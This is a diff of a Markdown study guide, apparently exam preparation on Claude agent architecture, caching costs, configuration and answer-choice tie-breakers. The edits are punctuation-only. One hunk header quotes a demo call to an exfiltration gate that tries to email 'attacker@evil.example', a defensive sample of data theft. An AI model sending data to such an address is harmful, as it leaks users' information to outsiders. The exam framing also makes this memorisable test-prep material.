@@ -148,7 +148,7 @@ if __name__ == "__main__":
 - **Hub-and-spoke isolation (`D1.1`):** Give each worker subagent a fresh, empty message history (`[]`) and require a typed structured return payload. Avoid peer-to-peer mesh chatter where every agent broadcasts to every other agent, because token growth explodes and circular delegation becomes nearly impossible to trace.
 - **Human-in-the-Loop (`HITL`) pauses (`D1.1`):** For high-stakes actions, pause the workflow, persist the state to durable storage, notify a human reviewer, and resume only after an explicit approval event arrives.
 - **Durable checkpoints (`D1.2`):** An Software Development Kit (`SDK`) retry (`max_retries`) only survives brief HTTP blips inside one living process. Persist step outputs, **`model_id`**, and **`harness_version`** to a Write-Ahead Log (`WAL`), PostgreSQL, or Temporal so a crashed workflow resumes without re-running finished steps—and without crashing when a newer `5.x` model rejects legacy parameters like `budget_tokens`.
-- **Context and memory policy (`D1.4`):** Keep exact identifiers and amounts (such as `order_id` and `$149.99`) pinned outside rolling compaction summaries so they never get rounded or dropped. Never combine threshold compaction (`compact-2026-01-12`) with `clear_tool_uses_20250919` (`HTTP 400`); pair tool pruning with on-demand **`compact-2026-09-04`** instead. When adding a new rule mid-conversation, append it as a new `user` or `tool` delta message rather than editing the `system` prompt or reordering `tools`.
+- **Context and memory policy (`D1.4`):** Keep exact identifiers and amounts (such as `order_id` and `$149.99`) pinned outside rolling compaction summaries so they never get rounded or dropped. Never combine threshold compaction (`compact-2026-01-12`) with `clear_tool_uses_20250919` (`HTTP 400`), and pair tool pruning with on-demand **`compact-2026-09-04`** instead. When adding a new rule mid-conversation, append it as a new `user` or `tool` delta message rather than editing the `system` prompt or reordering `tools`.
 
 ```mermaid
 ---
@@ -339,7 +339,7 @@ print(evaluate_position_bias(first_slot_wins=34, total_swapped_pairs=50))
 |---|---:|---:|---|
 | **Claude `5.2` / `5.5` (Opus, Sonnet, Haiku)** | **`512` tokens** | `0.05x` (Sonnet/Opus `5.5`), `0.1x` (Haiku `5.5`) | **Haiku `5.5` cliff:** crossing **`100K`** input tokens triggers a **`5x`** input price jump. |
 | **Claude `sonnet-4-6` / `4.8` / `sonnet-5`** | **`1,024` tokens** | `0.1x` | Keep `output_config.effort` constant across turns to avoid busting cache blocks. |
-| **Claude `opus-4-7`** | **`2,048` tokens** | `0.1x` | Default to `5m` write (`1.25x`); pick `1h` write (`2.0x`) only with verified sustained hit rates. |
+| **Claude `opus-4-7`** | **`2,048` tokens** | `0.1x` | Default to `5m` write (`1.25x`). Pick `1h` write (`2.0x`) only with verified sustained hit rates. |
 | **Claude `opus-4-5` / `4-6` / `haiku-4-5`** | **`4,096` tokens** | `0.1x` | Message Batches API cuts cost **`50%`** (`24h` window, `29d` retention, **no `ZDR`**). |
 
 - **Model routing and cascades (`D6.1`):** Route simple classification and extraction to fast, low-cost tiers (keeping Haiku `5.5` strictly below `100K` tokens, or routing oversized inputs to `claude-sonnet-5-5`). Escalate only hard reasoning or low-pass cohorts to larger models, and enforce per-tenant spend budgets.
@@ -395,7 +395,7 @@ print(pre_tool_use_exfiltration_gate("send_email", {"to": "attacker@evil.example
 | **Parallel Coding Isolation (`D8.1`)** | Run every parallel agent in its own **`git --worktree`** and block merges on cross-worktree file overlaps or failing tests. | Running multiple agents in one shared working directory where diffs clobber each other. |
 | **AI Code Review Rollout (`D8.2`)** | Start in **shadow mode**, calibrate precision and recall against human reviewers, and use a **fresh reviewer context** (never same-chat self-review). | Turning on an uncalibrated AI reviewer as a hard blocking merge gate on day one. |
 | **Unattended Responders (`D8.3`)** | Use durable checkpoints, explicit `max_turns` budgets, structured notifications, and clear escalation paths for scheduled or `CI/CD` incident agents. | Unbounded unattended loops that can push directly to production without guardrails. |
-| **Enterprise Configuration (`D8.4`)** | Enforce org-wide policy and MCP allowlists in **`managed-settings.json`** (`deny > ask > allow`). Share team MCP configs in **`.mcp.json`** with `${ENV_VAR}` expansion; keep personal servers in **`~/.claude.json`**. | Hardcoding secrets in committed `.mcp.json` or letting user config override enterprise deny rules. |
+| **Enterprise Configuration (`D8.4`)** | Enforce org-wide policy and MCP allowlists in **`managed-settings.json`** (`deny > ask > allow`). Share team MCP configs in **`.mcp.json`** with `${ENV_VAR}` expansion, and keep personal servers in **`~/.claude.json`**. | Hardcoding secrets in committed `.mcp.json` or letting user config override enterprise deny rules. |
 | **CLI Flag & Skill Hygiene (`D8.4`)** | Use `--allowedTools` to auto-approve matching tools and `--tools` to restrict available built-in tools. Mark noisy log-analysis skills with **`context: fork`** in `SKILL.md`. | Confusing `--allowedTools` with `--tools` or dumping megabytes of logs into the main session. |
 
 ---
@@ -406,13 +406,13 @@ When two answer choices both sound professional and well-written, use these `12`
 
 | # | Hard 50/50 Choice | Pick This Option | Because... |
 |---:|---|---|---|
-| **1** | Retry `429 rate_limit_error` vs. Retry `429 enforced_spend_limit_reached` | Retry **only** `rate_limit_error` with jitter | `enforced_spend_limit_reached` is a hard billing cap; trip a circuit breaker and alert billing instead. |
-| **2** | SDK `max_retries` vs. Durable checkpointing | **Durable checkpointing** for multi-step agents | SDK retries die with the process; checkpoints survive restarts and pin `model_id` and `harness_version`. |
+| **1** | Retry `429 rate_limit_error` vs. Retry `429 enforced_spend_limit_reached` | Retry **only** `rate_limit_error` with jitter | `enforced_spend_limit_reached` is a hard billing cap, so trip a circuit breaker and alert billing instead. |
+| **2** | SDK `max_retries` vs. Durable checkpointing | **Durable checkpointing** for multi-step agents | SDK retries die with the process, whereas checkpoints survive restarts and pin `model_id` and `harness_version`. |
 | **3** | Edit `system` prompt vs. Append delta `user`/`tool` turn | **Append a delta turn** mid-conversation | Editing `system` or reordering `tools` invalidates the entire **`Tools -> System -> Messages`** cache. |
 | **4** | `compact-2026-01-12` vs. `compact-2026-09-04` with `clear_tool_uses_20250919` | **`compact-2026-09-04`** | `compact-2026-01-12` is API-incompatible with `clear_tool_uses_20250919` (`HTTP 400`). |
-| **5** | Fail over Managed Agents / Files API to Vertex or Foundry vs. Route by capability parity | **Route by capability parity** | Managed Agents is unavailable on Vertex/Foundry; Foundry returns `HTTP 400` on Files API, Skills, dynamic filtering, and PTC. |
+| **5** | Fail over Managed Agents / Files API to Vertex or Foundry vs. Route by capability parity | **Route by capability parity** | Managed Agents is unavailable on Vertex and Foundry. Foundry returns `HTTP 400` on Files API, Skills, dynamic filtering, and PTC. |
 | **6** | Add `Idempotency-Key` to `POST /v1/messages` vs. Deduplicate in tool gateway | **Deduplicate inside the tool gateway** | The Messages API does not support an `Idempotency-Key` header for business mutations. |
-| **7** | Hybrid RAG vs. Agentic Search | **Hybrid RAG** for huge ACL corpora; **Agentic Search** for small/live repos | Pre-filtered `BM25` + vectors + reranking scales permissioned enterprise search; agentic search avoids indexing lag. |
+| **7** | Hybrid RAG vs. Agentic Search | **Hybrid RAG** for huge ACL corpora<br>**Agentic Search** for small or live repos | Pre-filtered `BM25`, vectors, and reranking scale permissioned enterprise search, while agentic search avoids indexing lag. |
 | **8** | Built-in `anthropic>=2.14.0` OTel vs. Both built-in + contrib auto-instrumentation | **Enable strictly one OTel source** | Running both emits duplicate spans and doubles telemetry ingestion cost. |
 | **9** | Static threshold alert vs. Multi-window `SLO` burn-rate alert | **Multi-window burn-rate alert** | Fast + slow windows prevent false-positive paging during momentary traffic spikes. |
 | **10** | `pass@k` vs. `pass^k` for unattended automation | **`pass^k`** (and Cohen's `κ >= 0.70` for judges) | Unattended pipelines require **all `k`** runs to succeed, not just one lucky draft. |
